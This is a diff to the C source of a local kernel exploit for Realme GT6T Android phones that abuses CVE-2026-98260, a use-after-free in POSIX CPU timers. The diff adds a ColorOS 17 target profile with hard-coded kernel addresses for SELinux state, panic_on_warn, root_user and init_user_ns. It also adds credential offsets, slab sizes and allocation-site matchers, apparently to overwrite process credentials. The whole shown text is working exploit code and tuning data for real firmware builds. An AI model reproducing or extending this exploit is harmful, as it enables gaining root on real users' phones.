@@ -14,18 +14,22 @@
  */
 
 /*
- * trigger - Realme GT6T, triple profile (build 1200 / build 1310 / build 1320).
+ * trigger - Realme GT6T, quad profile (build 1200 / 1310 / 1320 / COS17).
  *
  * Targets (auto-selected from uname -r at startup):
- *   1200 : Linux 6.1.141-android14-11-o-gf61012bbfa24, 4K pages.
- *   1310 : Linux 6.1.157-android14-11-o-g00d81d97d759, 4K pages.
- *   1320 : Linux 6.1.157-android14-11-o-g81a959b30460, 4K pages.
- * Profiles: vmlinux-to-elf (99,610 / 100,327 kallsyms), capstone disasm.
+ *   1200  : Linux 6.1.141-android14-11-o-gf61012bbfa24, 4K pages.
+ *   1310  : Linux 6.1.157-android14-11-o-g00d81d97d759, 4K pages.
+ *   1320  : Linux 6.1.157-android14-11-o-g81a959b30460, 4K pages.
+ *   COS17 : Linux 6.1.157-android14-11-o-gfa18a61ca1b1, 4K pages.
+ *           (ColorOS 17 / 17.0.1.200)
+ * Profiles: vmlinux-to-elf (99,610 / 100,327 / 100,021 kallsyms), capstone
+ *   disasm.
  * KASLR   : on, 2 MB-aligned.
  *
  * Vulnerability: CVE-2026-98260 (POSIX CPU timer UAF).
- *   Verified NOT fixed in 6.1.157: begin_new_exec still calls
- *   posix_cpu_timers_exit at +0x5ec, i.e. after unshare_files/set_mm_exe_file.
+ *   Verified NOT fixed in 6.1.157 (1310/1320/COS17) nor 6.1.141 (1200):
+ *   begin_new_exec still calls posix_cpu_timers_exit after
+ *   unshare_files/set_mm_exe_file (+0x5ec on 1310/1320, +0x5fc on COS17).
  *   The upstream fix ("exec: Cleanup POSIX timers right after de_thread()")
  *   would place it at ~+0x320. It is not backported to 6.1.y.
  *   The 6.1.141 build is in the same pre-fix state.
@@ -109,7 +113,7 @@ struct target_profile
      *   task_alloc_site_low21 - [20:0] of the instruction after the
      *     `bl kmem_cache_alloc_node` in copy_process (KASLR-immune).
      *   task_alloc_bytes      - task_struct cache size, only a fallback
-     *     (6.1.157 makes this a runtime value).
+     *     (1310/1320 make this a runtime value; 1200/COS17 use 0x12c0).
      */
     unsigned long long task_alloc_site_low21;
     unsigned long long task_alloc_bytes;
@@ -176,6 +180,67 @@ static const struct target_profile profile_gt6t_1310 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
 };
 
+/*
+ * Realme GT6T build 1320 - Linux 6.1.157-android14-11-o-g81a959b30460, 4K pages.
+ */
+static const struct target_profile profile_gt6t_1320 = {
+    "gt6t-1320",
+    "6.1.157-android14-11-o-g81a959b30460",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc00842aa28ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x02aa28ULL,            /* timer_site_low21                        */
+    0xffffffc00a29d320ULL,  /* selinux_state_static                    */
+    0xffffffc00a04b2ccULL,  /* panic_on_warn_static                    */
+    0x04e824ULL,            /* copy_process_low21                      */
+    0xffffffc00a070d40ULL,  /* root_user_static                        */
+    0xffffffc00a070ab0ULL,  /* init_user_ns_static                     */
+    0xffffffc00a0725c8ULL,  /* init_ucounts_static                     */
+    0xffffffc00a072060ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffc000000000ULL,  /* linear_max                              */
+    0x04e984ULL,            /* task_alloc_site_low21: copy_process+0x160 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+};
+
+/*
+ * Realme GT6T ColorOS 17 (17.0.1.200) -
+ * Linux 6.1.157-android14-11-o-gfa18a61ca1b1, 4K pages.
+ *
+ * do_timer_create+0xa8 (CBZ x0 after BL kmem_cache_alloc) confirmed:
+ *   +0x9c mov w1,#0xdc0 (GFP_KERNEL|__GFP_ZERO)
+ *   +0xa0 ldr x0,[posix_timers_cache]
+ *   +0xa4 bl  kmem_cache_alloc
+ *   +0xa8 cbz x0,<err>
+ * copy_process+0x160 (CBNZ x0 after BL kmem_cache_alloc_node) confirmed.
+ * posix_timers_cache: obj_size=0x108 (init_posix_timers mov w1,#0x108),
+ * order-1 slab (8KB), 31 objects.
+ * No CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE in this build: fork_init passes the
+ * fixed task_struct size 0x12c0. CRED_REQ=0xb0 (SLAB_HWCACHE_ALIGN ->
+ * CRED_ALLOC=0xc0), OFF_TASK_CRED=0x838 confirmed from prepare_creds,
+ * SELINUX_BLOB_OFF=0x8 (integrity LSM precedes selinux in CONFIG_LSM),
+ * k_itimer timerqueue node offset 0x78 confirmed from posix_cpu_timer_del.
+ * KASLR is on; link addresses need +slide at runtime.
+ * Low-21-bit values are KASLR-immune (slide is 2MB-aligned).
+ */
+static const struct target_profile profile_gt6t_cos17 = {
+    "gt6t-cos17",
+    "6.1.157-android14-11-o-gfa18a61ca1b1",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc00844bc68ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x04bc68ULL,            /* timer_site_low21                        */
+    0xffffffc00a29bda0ULL,  /* selinux_state_static                    */
+    0xffffffc00a04b2c8ULL,  /* panic_on_warn_static                    */
+    0x1ec5ccULL,            /* copy_process_low21                      */
+    0xffffffc00a070d40ULL,  /* root_user_static                        */
+    0xffffffc00a070ab0ULL,  /* init_user_ns_static                     */
+    0xffffffc00a0725c8ULL,  /* init_ucounts_static                     */
+    0xffffffc00a072060ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffc000000000ULL,  /* linear_max                              */
+    0x1ec72cULL,            /* task_alloc_site_low21: copy_process+0x160 */
+    0x12c0ULL,              /* task_alloc_bytes (fixed in this build)   */
+};
+
 static const struct target_profile *g_tgt = &profile_gt6t_1310;
 static char g_device[128] = "unknown";
 static char g_kernel[256] = "unknown";
@@ -199,18 +264,18 @@ static char g_kernel[256] = "unknown";
 #define INIT_UCOUNTS_STATIC (g_tgt->init_ucounts_static)
 #define INIT_GROUPS_STATIC (g_tgt->init_groups_static)
 
-/* GT6T build-1310-specific build constants. */
+/* GT6T build constants (identical across 1200 / 1310 / 1320 / COS17). */
 #define TIMER_ALLOC 0x108ULL
 #define CRED_REQ 0xb0ULL
 #define CRED_ALLOC 0xc0ULL
 #define CRED_UID_OFF 0x4ULL
 #define OFF_TASK_CRED 0x838ULL
 /*
- * task_struct cache size. Build 1200 has a fixed 0x12c0; build 1310 enables
- * CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE, so fork_init passes the runtime
- * arch_task_struct_size (0x12c0 + optional vendor extension up to 1024).
- * The size is therefore only a fallback; the call-site tag below is the
- * reliable matcher.
+ * task_struct cache size. Builds 1200 and COS17 have a fixed 0x12c0; builds
+ * 1310 and 1320 enable CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE, so fork_init
+ * passes the runtime arch_task_struct_size (0x12c0 + optional vendor
+ * extension up to 1024). The size is therefore only a fallback; the call-site
+ * tag below is the reliable matcher on every build.
  */
 #define TASK_ALLOC_BYTES (g_tgt->task_alloc_bytes)
 /*
@@ -511,11 +576,11 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
             continue;
 
         /*
-         * 6.1.157 is built with CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE, so the
-         * task_struct slab object size is decided at boot and is no longer
-         * the fixed 0x12c0. Match the allocation call site inside
+         * Builds 1310/1320 are built with CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE,
+         * so the task_struct slab object size is decided at boot and is no
+         * longer the fixed 0x12c0. Match the allocation call site inside
          * copy_process (+0x160, right after `bl kmem_cache_alloc_node`)
-         * instead; keep the old size as a fallback.
+         * instead; keep the fixed size as a fallback for 1200/COS17.
          */
         if ((site & 0x1fffffULL) != TASK_ALLOC_SITE_LOW21 &&
             req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES)
@@ -2046,28 +2111,11 @@ static int wait_child_main(const char *mode)
  * Profiles known to this binary, in preference order. Adding a new build is
  * just one more entry: fill in the struct, add it here, rebuild.
  */
-static const struct target_profile profile_gt6t_1320 = {
-    "gt6t-1320",
-    "6.1.157-android14-11-o-g81a959b30460",
-    4096UL, 12, 1, 8192UL,
-    0xffffffc00842aa28ULL,  /* static_timer_site: do_timer_create+0xa8 */
-    0x02aa28ULL,            /* timer_site_low21                        */
-    0xffffffc00a29d320ULL,  /* selinux_state_static                    */
-    0xffffffc00a04b2ccULL,  /* panic_on_warn_static                    */
-    0x04e824ULL,            /* copy_process_low21                      */
-    0xffffffc00a070d40ULL,  /* root_user_static                        */
-    0xffffffc00a070ab0ULL,  /* init_user_ns_static                     */
-    0xffffffc00a0725c8ULL,  /* init_ucounts_static                     */
-    0xffffffc00a072060ULL,  /* init_groups_static                      */
-    0xffffff0000000000ULL,  /* linear_min                              */
-    0xffffffc000000000ULL,  /* linear_max                              */
-    0x04e984ULL,            /* task_alloc_site_low21: copy_process+0x160 */
-    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
-};
 static const struct target_profile *const g_profiles[] = {
     &profile_gt6t_1200,
     &profile_gt6t_1310,
     &profile_gt6t_1320,
+    &profile_gt6t_cos17,
 };
 
 #define NPROFILES (sizeof(g_profiles) / sizeof(g_profiles[0]))
